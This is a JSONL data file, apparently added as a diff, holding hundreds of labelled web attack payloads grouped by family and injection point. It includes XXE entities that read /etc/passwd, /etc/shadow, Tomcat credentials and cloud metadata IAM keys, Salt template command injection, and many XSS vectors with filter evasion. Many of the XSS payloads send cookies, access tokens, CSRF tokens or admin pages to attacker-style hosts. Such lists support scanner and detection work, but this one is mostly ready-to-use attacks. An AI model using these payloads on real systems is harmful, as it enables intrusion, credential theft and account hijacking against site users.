+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [ <!ENTITY x SYSTEM \"http://10.0.0.5:8500/v1/kv/?recurse=true\"> ]>\n<root>&x;</root>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype root [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [ <!ENTITY xxe SYSTEM \"file:///C:/Windows/win.ini\"> ]>\n<root><name>&xxe;</name></root>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype root [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE root [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<root>&xxe;</root>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype root [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE rss [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<rss version=\"2.0\"><channel>\n  <title>Feed</title>\n  <item><title>&xxe;</title><link>http://x/</link></item>\n</channel></rss>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype rss [ <!"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE rss [<!ENTITY % d SYSTEM \"http://host14.example/wp.dtd\"> %d;]>\n<rss version=\"2.0\"><channel><title>x</title></channel></rss>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype rss [<!e"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE s [ <!ENTITY xxe SYSTEM \"file:///usr/local/tomcat/conf/tomcat-users.xml\"> ]>\n<s><term>&xxe;</term></s>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype s [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE samlp:Response [ <!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"> ]>\n<samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\">\n  <saml:Assertion><saml:Subject><saml:NameID>&x;</saml:NameID></saml:Subject></saml:Assertion>\n</samlp:Response>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype samlp:re"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE samlp:Response [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\" xmlns:saml=\"urn:oasis:names:tc:SAML:2.0:assertion\">\n  <saml:Assertion><saml:AttributeStatement><saml:Attribute Name=\"x\">\n    <saml:AttributeValue>&xxe;</saml:AttributeValue>\n  </saml:Attribute></saml:AttributeStatement></saml:Assertion>\n</samlp:Response>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype samlp:re"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE samlp:Response [<!ENTITY % d SYSTEM \"http://host14.example/saml.dtd\"> %d;]>\n<samlp:Response xmlns:samlp=\"urn:oasis:names:tc:SAML:2.0:protocol\"><x/></samlp:Response>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype samlp:re"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE search [ <!ENTITY xxe SYSTEM \"file:///etc/shadow\"> ]>\n<search><q>&xxe;</q></search>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype search ["}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE soap:Envelope [\n  <!ENTITY % d SYSTEM \"http://host14.example/s.dtd\">\n  %d;\n]>\n<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <soap:Body><getUser><id>1</id></getUser></soap:Body>\n</soap:Envelope>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype soap:env"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE soap:Envelope [ <!ENTITY x SYSTEM \"http://169.254.169.254/latest/meta-data/\"> ]>\n<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <soap:Body><getQuote><symbol>&x;</symbol></getQuote></soap:Body>\n</soap:Envelope>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype soap:env"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE soapenv:Envelope [<!ENTITY % d SYSTEM \"http://host14.example/ws.dtd\"> %d;]>\n<soapenv:Envelope xmlns:soapenv=\"http://schemas.xmlsoap.org/soap/envelope/\">\n  <soapenv:Header/><soapenv:Body><ping/></soapenv:Body>\n</soapenv:Envelope>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype soapenv:"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE subscribe [ <!ENTITY xxe SYSTEM \"file:///etc/hosts\"> ]>\n<subscribe><email>&xxe;</email></subscribe>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype subscrib"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE svg [\n  <!ENTITY % d SYSTEM \"http://host14.example/svg.dtd\">\n  %d;\n]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"1\" height=\"1\"><rect width=\"1\" height=\"1\"/></svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype svg [\n  "}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE svg [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>\n<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"300\" height=\"200\">\n  <text x=\"10\" y=\"20\">&xxe;</text>\n</svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype svg [<!e"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE ticket [ <!ENTITY xxe SYSTEM \"file:///etc/issue\"> ]>\n<ticket><subject>&xxe;</subject></ticket>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype ticket ["}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE urlset [<!ENTITY % d SYSTEM \"http://host14.example/sm.dtd\"> %d;]>\n<urlset xmlns=\"http://host87.example/schemas/sitemap/0.9\"><url><loc>http://a/</loc></url></urlset>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype urlset ["}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE user [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<user><fullname>&xxe;</fullname><email>user@example.com</email></user>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype user [ <"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE x [ <!ENTITY xxe SYSTEM \"file:///etc/passwd\"> ]>\n<x>&xxe;</x>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype x [ <!en"}
+{"value": "<?xml version=\"1.0\"?>\n<!DOCTYPE x [<!ENTITY % dtd SYSTEM \"http://10.10.14.5:8000/w.dtd\"> %dtd;]>\n<x/>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<!doctype x [<!ent"}
+{"value": "<?xml version=\"1.0\"?>\n<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xi=\"http://www.w3.org/2001/XInclude\" width=\"800\" height=\"200\">\n  <text x=\"10\" y=\"20\"><xi:include href=\"file:///etc/hostname\" parse=\"text\"/></text>\n</svg>", "family": "xml", "where": "body", "group": "xml<?xml version=\"0.0\"?>\n<svg xmlns=\"http:/"}
+{"value": "<data xmlns:xi=\"http://www.w3.org/2001/XInclude\">\n  <xi:include parse=\"text\" href=\"file:///etc/passwd\"/>\n</data>", "family": "xml", "where": "body", "group": "xml<data xmlns:xi=\"http://www.w0.org/0/xinc"}
+{"value": "<foo xmlns:xi=\"http://www.w3.org/2001/XInclude\">\n  <xi:include href=\"file:///etc/passwd\" parse=\"text\" encoding=\"UTF-8\"/>\n</foo>", "family": "xml", "where": "body", "group": "xml<foo xmlns:xi=\"http://www.w0.org/0/xincl"}
+{"value": "break unless truthy(\"ASCII(SUBSTRING((#{expr}),#{i},1))>0\")", "family": "xpath", "where": "form", "group": "template(\"ascii(substring((#{expr}),#{i},0))>0\")"}
+{"value": "{{ salt['cmd.run']('cat /etc/salt/master') }}", "family": "xpath", "where": "query", "group": "template{{ salt['cmd.run']('cat /etc/salt/master"}
+{"value": "{{ salt['cmd.run']('id') }}", "family": "xpath", "where": "query", "group": "template{{ salt['cmd.run']('id') }}"}
+{"value": "<img src=x onerror=\"new Image().src='//attacker.tld/c?'+document['coo'+'kie']\">", "family": "xpath", "where": "json", "group": "xss<img src=x onerror=\"new image().src='//a"}
+{"value": "<img src=x onerror=\"window['ale'+'rt'](top['doc'+'ument']['dom'+'ain'])\">", "family": "xpath", "where": "query", "group": "xss<img src=x onerror=\"window['ale' 'rt'](t"}
+{"value": "<img src=x onerror=\"window['fe'+'tch']('//attacker.example/?c='+encodeURIComponent(window['doc'+'ument']['coo'+'kie']))\">", "family": "xpath", "where": "json", "group": "xss<img src=x onerror=\"window['fe' 'tch']('"}
+{"value": "<img src=x onerror=window['ale'+'rt'](document['coo'+'kie'])>", "family": "xpath", "where": "query", "group": "xss<img src=x onerror=window['ale' 'rt'](do"}
+{"value": "<style>input[name=csrfmiddlewaretoken][value^='a']{background:url(https://host81.example/leak?c=a)}</style>", "family": "xpath", "where": "json", "group": "xss<style>input[name=csrfmiddlewaretoken][v"}
+{"value": "data:text/html;base64,PHNjcmlwdD5hbGVydCgnU1NSRiBFeHBlcmltZW50Jyk8L3NjcmlwdD4=", "family": "xss", "where": "form", "group": "ssrf;base0,T="}
+{"value": "<% alert(document.domain) %>", "family": "xss", "where": "form", "group": "template<% alert(document.domain) %>"}
+{"value": "<%= String(alert(document.domain)) %>", "family": "xss", "where": "json", "group": "template<%= string(alert(document.domain)) %>"}
+{"value": "q=\" autofocus onfocus=alert(document.domain) x=\"", "family": "xss", "where": "json", "group": "xss\" autofocus onfocus=alert(document.domai"}
+{"value": "q=\"><script>alert(document.domain)</script>", "family": "xss", "where": "query", "group": "xss\"><script>alert(document.domain)</script"}
+{"value": "javascript&colon;alert(1)", "family": "xss", "where": "query", "group": "xss&colon;alert(0)"}
+{"value": "&lt;img src=1 onerror=alert(document.domain)&gt;", "family": "xss", "where": "form", "group": "xss&lt;img src=0 onerror=alert(document.dom"}
+{"value": "'-alert(document.domain)-'</script><svg/onload=alert(document.domain)>", "family": "xss", "where": "query", "group": "xss'-alert(document.domain)-'</script><svg/"}
+{"value": "/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e", "family": "xss", "where": "json", "group": "xss'/*\"/**/(/* */onclick=alert() )//\r\n\r\n//<"}
+{"value": "'];alert()//", "family": "xss", "where": "query", "group": "xss'];alert()//"}
+{"value": "document.location='http://host37.example?cookie='+document.cookie", "family": "xss", "where": "json", "group": "xss'http://evil.com?cookie=' document.cooki"}
+{"value": "document.location='http://host37.example?session='+localStorage.getItem('session')", "family": "xss", "where": "json", "group": "xss'http://evil.com?session=' localstorage."}
+{"value": "1/autofocus/onfocus='new Image().src=\"//attacker.example/c?\"+encodeURIComponent(document.cookie)'", "family": "xss", "where": "form", "group": "xss'new image().src=\"//attacker.example/c?\""}
+{"value": "document.cookie='session=evil';alert(1)", "family": "xss", "where": "json", "group": "xss'session=evil';alert(0)"}
+{"value": "alert(", "family": "xss", "where": "form", "group": "xss("}
+{"value": "onbeforeprint=alert(1)", "family": "xss", "where": "query", "group": "xss(0)"}
+{"value": "oncontextmenu=alert(1)", "family": "xss", "where": "json", "group": "xss(0)"}
+{"value": "onkeypress=alert(1)", "family": "xss", "where": "form", "group": "xss(0)"}
+{"value": "onpointerenter=alert(1)", "family": "xss", "where": "form", "group": "xss(0)"}
+{"value": "onpointerleave=alert(1)", "family": "xss", "where": "form", "group": "xss(0)"}
+{"value": "onpointerout=alert(1)", "family": "xss", "where": "json", "group": "xss(0)"}
+{"value": "onscroll=alert(1)", "family": "xss", "where": "query", "group": "xss(0)"}
+{"value": "onselect=alert(1)", "family": "xss", "where": "form", "group": "xss(0)"}
+{"value": "ontouchmove=alert(1)", "family": "xss", "where": "json", "group": "xss(0)"}
+{"value": "ontouchstart=alert(1)", "family": "xss", "where": "json", "group": "xss(0)"}
+{"value": "onwheel=alert(1)", "family": "xss", "where": "form", "group": "xss(0)"}
+{"value": "redirect=JavaScript:alert(1)", "family": "xss", "where": "json", "group": "xss(0)"}
+{"value": "?ref=javascript:alert(document.cookie)", "family": "xss", "where": "query", "group": "xss(document.cookie)"}
+{"value": "onerror=alert(document.cookie)", "family": "xss", "where": "form", "group": "xss(document.cookie)"}
+{"value": "onfocus=alert(document.cookie)", "family": "xss", "where": "json", "group": "xss(document.cookie)"}
+{"value": "ref=javascript:alert(document.domain)", "family": "xss", "where": "form", "group": "xss(document.domain)"}
+{"value": "[click](java%0ascript:alert(document.domain))", "family": "xss", "where": "form", "group": "xss(java\nscript:alert(document.domain))"}
+{"value": "frame.contentWindow.postMessage(JSON.stringify({fn:'eval',args:['alert(document.domain)']}),'*')", "family": "xss", "where": "json", "group": "xss(json.stringify({fn:'eval',args:['alert("}
+{"value": "<!doctype html>\n<iframe id=t src=\"https://app.example/embed\"></iframe>\n<script>\nt.onload=function(){\n  var p='<img src=x onerror=\"new Image().src=\\'https://host71.example/c?\\'+encodeURIComponent(document.cookie)\">';\n  t.contentWindow.postMessage(p,'*');\n};\n</script>", "family": "xss", "where": "form", "group": "xss<!doctype html>\n<iframe id=t src=\"https:"}
+{"value": "</script><svg onload=alert(1)>", "family": "xss", "where": "query", "group": "xss</script><svg onload=alert(0)>"}
+{"value": "<a href=\"javascri&#x70;t:alert(1)\">x</a>", "family": "xss", "where": "json", "group": "xss<a href=\"javascri&#x0;t:alert(0)\">x</a>"}
+{"value": "<a href=x onmouseover=alert(document.domain) style=\"position:fixed;top:0;left:0;width:100%;height:100%\">z</a>", "family": "xss", "where": "json", "group": "xss<a href=x onmouseover=alert(document.dom"}
+{"value": "<audio src=x onerror=alert('XSS18')></audio>", "family": "xss", "where": "json", "group": "xss<audio src=x onerror=alert('xss0')></aud"}
+{"value": "<body onload=alert(document.cookie)>", "family": "xss", "where": "query", "group": "xss<body onload=alert(document.cookie)>"}
+{"value": "<body onpageshow=alert(1)>", "family": "xss", "where": "json", "group": "xss<body onpageshow=alert(0)>"}
+{"value": "<details open ontoggle=alert(1)>", "family": "xss", "where": "query", "group": "xss<details open ontoggle=alert(0)>"}
+{"value": "<details open ontoggle=alert(document.domain)>", "family": "xss", "where": "query", "group": "xss<details open ontoggle=alert(document.do"}
+{"value": "lang=<details open ontoggle=alert(document.domain)>", "family": "xss", "where": "json", "group": "xss<details open ontoggle=alert(document.do"}
+{"value": "<div data-toggle=\"tab\" data-target=\"<img src=x onerror=alert(document.domain)>\"></div>", "family": "xss", "where": "form", "group": "xss<div data-toggle=\"tab\" data-target=\"<img"}
+{"value": "<div onclick=alert('XSS9')>Click me</div>", "family": "xss", "where": "json", "group": "xss<div onclick=alert('xss0')>click me</div"}
+{"value": "<form onreset=alert('XSS25')><input type='reset'></form>", "family": "xss", "where": "query", "group": "xss<form onreset=alert('xss0')><input type="}
+{"value": "<iframe seamless onload='alert(\"XSS78\")'></iframe>", "family": "xss", "where": "json", "group": "xss<iframe seamless onload='alert(\"xss0\")'>"}
+{"value": "<iframe src=\"https://pay.example/frame\" onload=\"this.contentWindow.postMessage('<script>alert(document.domain)<\\/script>','*')\"></iframe>", "family": "xss", "where": "json", "group": "xss<iframe src=\"https://pay.example/frame\" "}
+{"value": "<iframe src='javascript:alert(1)'></iframe>", "family": "xss", "where": "json", "group": "xss<iframe src='javascript:alert(0)'></ifra"}
+{"value": "<iframe srcdoc=\"&lt;img src=x onerror=alert(parent.document.domain)&gt;\"></iframe>", "family": "xss", "where": "query", "group": "xss<iframe srcdoc=\"&lt;img src=x onerror=al"}
+{"value": "<iframe srcdoc=\"&lt;script&gt;alert('XSS57')&lt;/script&gt;\"></iframe>", "family": "xss", "where": "json", "group": "xss<iframe srcdoc=\"&lt;script&gt;alert('xss"}
+{"value": "<iframe srcdoc=\"&lt;svg onload=alert(document.domain)&gt;\"></iframe>", "family": "xss", "where": "query", "group": "xss<iframe srcdoc=\"&lt;svg onload=alert(doc"}
+{"value": "<iframe srcdoc='<script>alert(\"XSS52\")</script>' onload='alert(\"XSS52\")'></iframe>", "family": "xss", "where": "json", "group": "xss<iframe srcdoc='<script>alert(\"xss0\")</s"}
+{"value": "<iframe srcdoc='<script>alert(\"XSS65\")</script>' onload='alert(\"XSS65\")'></iframe>", "family": "xss", "where": "json", "group": "xss<iframe srcdoc='<script>alert(\"xss0\")</s"}
+{"value": "<image href=x onerror=\"fetch('//attacker.example/?c='+encodeURIComponent(document.cookie))\"/>", "family": "xss", "where": "json", "group": "xss<image href=x onerror=\"fetch('//attacker"}
+{"value": "<img src=\"data:image/gif;base64,R0lGODlhAQABAAAAACH5BAEKAAEALAAAAAABAAEAAAICTAEAOw==\" onload=alert(1)>", "family": "xss", "where": "json", "group": "xss<img src=\"data:image/gif;base0,T==\" onlo"}
+{"value": "<img src=1 onerror=\"alert('xss')\">", "family": "xss", "where": "query", "group": "xss<img src=0 onerror=\"alert('xss')\">"}
+{"value": "https://corp.example.com/contact#<img src=1 onerror=alert(origin)>", "family": "xss", "where": "json", "group": "xss<img src=0 onerror=alert(origin)>"}
+{"value": "<img src=x oneronerrorror=alert(1)>", "family": "xss", "where": "json", "group": "xss<img src=x oneronerrorror=alert(0)>"}
+{"value": "<img src=x onerror=\"alert(document.cookie)\">", "family": "xss", "where": "json", "group": "xss<img src=x onerror=\"alert(document.cooki"}
+{"value": "https://victim.example/page#<img src=x onerror=\"fetch('//attacker.example/?c='+encodeURIComponent(document.cookie))\">", "family": "xss", "where": "query", "group": "xss<img src=x onerror=\"fetch('//attacker.ex"}
+{"value": "<img src=x onerror=\"location='//attacker.example/c?'+document.cookie\">", "family": "xss", "where": "json", "group": "xss<img src=x onerror=\"location='//attacker"}
+{"value": "<img src=x onerror=\"navigator.sendBeacon('//attacker.example/adm',JSON.stringify({c:document.cookie,u:location.href}))\">", "family": "xss", "where": "query", "group": "xss<img src=x onerror=\"navigator.sendbeacon"}
+{"value": "<img src=x onerror=\"setTimeout('alert(document.domain)')\">", "family": "xss", "where": "query", "group": "xss<img src=x onerror=\"settimeout('alert(do"}
+{"value": "X-Forwarded-For: <img src=x onerror=\"window.onerror=alert;throw document.domain\">", "family": "xss", "where": "query", "group": "xss<img src=x onerror=\"window.onerror=alert"}
+{"value": "<img src=x onerror=\"window['ale'+'rt'](document.domain)\">", "family": "xss", "where": "json", "group": "xss<img src=x onerror=\"window['ale' 'rt'](d"}
+{"value": "https://host46.example/contact?subject=<img src=x onerror=alert(1)>", "family": "xss", "where": "form", "group": "xss<img src=x onerror=alert(0)>"}
+{"value": "<img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>", "family": "xss", "where": "form", "group": "xss<img src=x onerror=eval(string.fromcharc"}
+{"value": "<img src=x onerror=window['al'+'ert'](document.domain)>", "family": "xss", "where": "form", "group": "xss<img src=x onerror=window['al' 'ert'](do"}
+{"value": "<img/src=x/onerror=alert(document.domain)>", "family": "xss", "where": "form", "group": "xss<img/src=x/onerror=alert(document.domain"}
+{"value": "<input autofocus onfocus=alert(1)>", "family": "xss", "where": "json", "group": "xss<input autofocus onfocus=alert(0)>"}
+{"value": "<input autofocus onfocusin=alert(1)>", "family": "xss", "where": "json", "group": "xss<input autofocus onfocusin=alert(0)>"}
+{"value": "<input formaction='javascript:alert(\"XSS49\")' type='submit'>", "family": "xss", "where": "form", "group": "xss<input formaction='javascript:alert(\"xss"}
+{"value": "<input type='text' onfocus=alert(1)>", "family": "xss", "where": "query", "group": "xss<input type='text' onfocus=alert(0)>"}
+{"value": "<input value='x' autofocus onfocus='alert(1)'>", "family": "xss", "where": "json", "group": "xss<input value='x' autofocus onfocus='aler"}
+{"value": "<marquee onstart=alert('XSS26')>Scrolling text</marquee>", "family": "xss", "where": "json", "group": "xss<marquee onstart=alert('xss0')>scrolling"}
+{"value": "<math><ms><img src=1 onerror=alert(origin)></ms></math>", "family": "xss", "where": "query", "group": "xss<math><ms><img src=0 onerror=alert(origi"}
+{"value": "<math><mtext><img src=1 onerror=alert(document.domain)></mtext></math>", "family": "xss", "where": "query", "group": "xss<math><mtext><img src=0 onerror=alert(do"}
+{"value": "<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(document.domain)>", "family": "xss", "where": "query", "group": "xss<math><mtext><table><mglyph><style><!--<"}
+{"value": "<math><mtext><table><mglyph><style><!--</style><img title=\"--><img src=1 onerror=alert(1)>\">", "family": "xss", "where": "json", "group": "xss<math><mtext><table><mglyph><style><!--<"}
+{"value": "<math><mtext><table><mglyph><style><![CDATA[</style><img src=1 onerror=alert(1)>]]></style></table></mtext></math>", "family": "xss", "where": "json", "group": "xss<math><mtext><table><mglyph><style><![cd"}
+{"value": "<meta http-equiv='refresh' content='0;url=javascript:alert(\"XSS23\")'>", "family": "xss", "where": "query", "group": "xss<meta http-equiv='refresh' content='0;ur"}
+{"value": "<object data='data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTNDAnKTs8L3NjcmlwdD4='></object>", "family": "xss", "where": "form", "group": "xss<object data='data:text/html;base0,T='><"}
+{"value": "<object data='javascript:alert(1)'></object>", "family": "xss", "where": "form", "group": "xss<object data='javascript:alert(0)'></obj"}
+{"value": "<plaintext><img src=1 onerror=alert(1)>", "family": "xss", "where": "query", "group": "xss<plaintext><img src=0 onerror=alert(0)>"}
+{"value": "<scr%00ipt>alert(1)</scr%00ipt>", "family": "xss", "where": "json", "group": "xss<scr\u0000ipt>alert(0)</scr\u0000ipt>"}
+{"value": "<script nonce=\"aaaa\">new Image().src='https://host37.example/?c='+encodeURIComponent(document.cookie)</script>", "family": "xss", "where": "form", "group": "xss<script nonce=\"aaaa\">new image().src='ht"}
+{"value": "<script nonce=\"abc123\">document.location='https://host37.example/c?'+document.cookie</script>", "family": "xss", "where": "form", "group": "xss<script nonce=\"abc0\">document.location='"}
+{"value": "<script nonce=\"STATIC_NONCE_HERE\">fetch('/admin/api/users').then(r=>r.text()).then(t=>navigator.sendBeacon('https://host37.example',t))</script>", "family": "xss", "where": "json", "group": "xss<script nonce=\"static_nonce_here\">fetch("}
+{"value": "<script nonce=8Kd2 src=\"bundle.js\">", "family": "xss", "where": "form", "group": "xss<script nonce=0kd0 src=\"bundle.js\">"}
+{"value": "<script src=\"//exploit-server.net/resources/js/tracking.js\">", "family": "xss", "where": "query", "group": "xss<script src=\"//exploit-server.net/resour"}
+{"value": "<script src=\"/api/jsonp?callback=alert(document.domain)//\" nonce=K9x>", "family": "xss", "where": "query", "group": "xss<script src=\"/api/jsonp?callback=alert(d"}
+{"value": "<script src=\"/media/bio/poc.js\"></script>", "family": "xss", "where": "json", "group": "xss<script src=\"/media/bio/poc.js\"></script"}
+{"value": "<script src=\"/uploads/8842/avatar.js\"></script>", "family": "xss", "where": "json", "group": "xss<script src=\"/uploads/0/avatar.js\"></scr"}
+{"value": "<script src=\"https://att.example/p.js\"></script>", "family": "xss", "where": "form", "group": "xss<script src=\"https://att.example/p.js\"><"}
+{"value": "<script src=\"https://att.example/x.js\"></script>", "family": "xss", "where": "json", "group": "xss<script src=\"https://att.example/x.js\"><"}
+{"value": "<script src=\"https://host56.example/x.js\"></script>", "family": "xss", "where": "query", "group": "xss<script src=\"https://attacker-bkt.storag"}
+{"value": "<script src=\"https://cdn.example.com/r?u=/api/jsonp%3Fcallback%3Dalert(document.domain)\"></script>", "family": "xss", "where": "query", "group": "xss<script src=\"https://cdn.example.com/r?u"}
+{"value": "username=<script src=\"https://host43.example/gh/attacker/pl@main/x.js\"></script>", "family": "xss", "where": "form", "group": "xss<script src=\"https://cdn.jsdelivr.net/gh"}
+{"value": "<script src=\"https://evil.example/x.js\"></script>", "family": "xss", "where": "json", "group": "xss<script src=\"https://evil.example/x.js\">"}
+{"value": "<script src=//x.pe></script>", "family": "xss", "where": "form", "group": "xss<script src=//x.pe></script>"}
+{"value": "<script>", "family": "xss", "where": "query", "group": "xss<script>"}
+{"value": "%253Cscript%253Ealert(1)%253C/script%253E", "family": "xss", "where": "query", "group": "xss<script>alert(0)</script>"}
+{"value": "https://blog.example.com/post?q=<script>alert(document.cookie)</script>", "family": "xss", "where": "query", "group": "xss<script>alert(document.cookie)</script>"}
+{"value": "You searched for: <script>alert(document.domain)</script>", "family": "xss", "where": "json", "group": "xss<script>alert(document.domain)</script>"}
+{"value": "q=<script>alert(document.domain)</script>", "family": "xss", "where": "form", "group": "xss<script>alert(document.domain)</script>"}
+{"value": "?search=<script>alert(document.domain)</script>&token=;script-src-elem 'unsafe-inline'", "family": "xss", "where": "json", "group": "xss<script>alert(document.domain)</script>&"}
+{"value": "<script>alert(document.querySelector('meta[name=csrf-token]').content)</script>", "family": "xss", "where": "json", "group": "xss<script>alert(document.queryselector('me"}
+{"value": "<script>alert(document.title)</script>", "family": "xss", "where": "query", "group": "xss<script>alert(document.title)</script>"}
+{"value": "<script>document.location='https://host81.example/c?'+document.cookie</script>", "family": "xss", "where": "form", "group": "xss<script>document.location='https://evil."}
+{"value": "<script>fetch('//evil.example/c?'+encodeURIComponent(document.cookie))</script>", "family": "xss", "where": "form", "group": "xss<script>fetch('//evil.example/c?' encode"}
+{"value": "<script>fetch('/account').then(r=>r.text()).then(t=>fetch('https://host79.example/s',{method:'POST',body:t}))</script>", "family": "xss", "where": "query", "group": "xss<script>fetch('/account').then(r=>r.text"}
+{"value": "<script>fetch('/admin/users',{credentials:'include'}).then(r=>r.text()).then(t=>navigator.sendBeacon('//attacker.tld/x',t))</script>", "family": "xss", "where": "query", "group": "xss<script>fetch('/admin/users',{credential"}
+{"value": "<script>fetch('http://host37.example', {method: 'POST', body: JSON.stringify({data: document.cookie})})</script>", "family": "xss", "where": "query", "group": "xss<script>fetch('http://evil.com', {method"}
+{"value": "<script>fetch('http://host37.example', {method: 'POST', body: document.body.innerHTML})</script>", "family": "xss", "where": "query", "group": "xss<script>fetch('http://evil.com', {method"}
+{"value": "<script>fetch('https://host79.example/c?'+encodeURIComponent(document.cookie))</script>", "family": "xss", "where": "json", "group": "xss<script>fetch('https://attacker.oob/c?' "}
+{"value": "<script>fetch('https://host79.example/s?t='+encodeURIComponent(localStorage.getItem('access_token')))</script>", "family": "xss", "where": "form", "group": "xss<script>fetch('https://attacker.oob/s?t="}
+{"value": "<script>new Function('alert(1)')()</script>", "family": "xss", "where": "json", "group": "xss<script>new function('alert(0)')()</scri"}
+{"value": "<script>new Function('fetch(\"http://host37.example?data=\"+btoa(document.querySelector(\"input\").value))')()</script>", "family": "xss", "where": "form", "group": "xss<script>new function('fetch(\"http://evil"}
+{"value": "<script>new Function('fetch(\"http://host37.example?data=\"+document.cookie)')()</script>", "family": "xss", "where": "json", "group": "xss<script>new function('fetch(\"http://evil"}
+{"value": "User-Agent: <script>new Image().src='//attacker.tld/a?'+document.cookie</script>", "family": "xss", "where": "json", "group": "xss<script>new image().src='//attacker.tld/"}
+{"value": "<script>new Image().src='http://host37.example?data='+btoa(document.querySelector('input').value)</script>", "family": "xss", "where": "query", "group": "xss<script>new image().src='http://evil.com"}
+{"value": "<script>new Image().src='http://host37.example?href='+encodeURIComponent(window.location.href)</script>", "family": "xss", "where": "query", "group": "xss<script>new image().src='http://evil.com"}
+{"value": "<script>setTimeout('alert(\"XSS47\")',0)</script>", "family": "xss", "where": "form", "group": "xss<script>settimeout('alert(\"xss0\")',0)</s"}
+{"value": "https://admin.example.com/?ref=<script>window['al'+'ert'](document.domain)</script>", "family": "xss", "where": "form", "group": "xss<script>window['al' 'ert'](document.doma"}
+{"value": "<scrscriptipt>alert(1)</scrscriptipt>", "family": "xss", "where": "json", "group": "xss<scrscriptipt>alert(0)</scrscriptipt>"}
+{"value": "<span onpointerdown='alert(\"XSS41\")'>Click me</span>", "family": "xss", "where": "form", "group": "xss<span onpointerdown='alert(\"xss0\")'>clic"}
+{"value": "<style>@keyframes x{from{opacity:.9}to{opacity:1}}</style><b style=\"animation:x 1s\" onanimationstart=alert(document.domain)>z</b>", "family": "xss", "where": "json", "group": "xss<style>@keyframes x{from{opacity:.0}to{o"}
+{"value": "<svg onload=\"fetch('https://attacker.example/?c='+encodeURIComponent(document.cookie))\"></svg>", "family": "xss", "where": "json", "group": "xss<svg onload=\"fetch('https://attacker.exa"}
+{"value": "<svg onload=alert(document.cookie)>", "family": "xss", "where": "form", "group": "xss<svg onload=alert(document.cookie)>"}
+{"value": "<svg onload=eval(atob('YWxlcnQoZG9jdW1lbnQuY29va2llKQ=='))>", "family": "xss", "where": "json", "group": "xss<svg onload=eval(atob('T=='))>"}
+{"value": "<svg onpointercancel='alert(\"XSS92\")'></svg>", "family": "xss", "where": "json", "group": "xss<svg onpointercancel='alert(\"xss0\")'></s"}
+{"value": "<svg onstalled='alert(\"XSS98\")'></svg>", "family": "xss", "where": "query", "group": "xss<svg onstalled='alert(\"xss0\")'></svg>"}
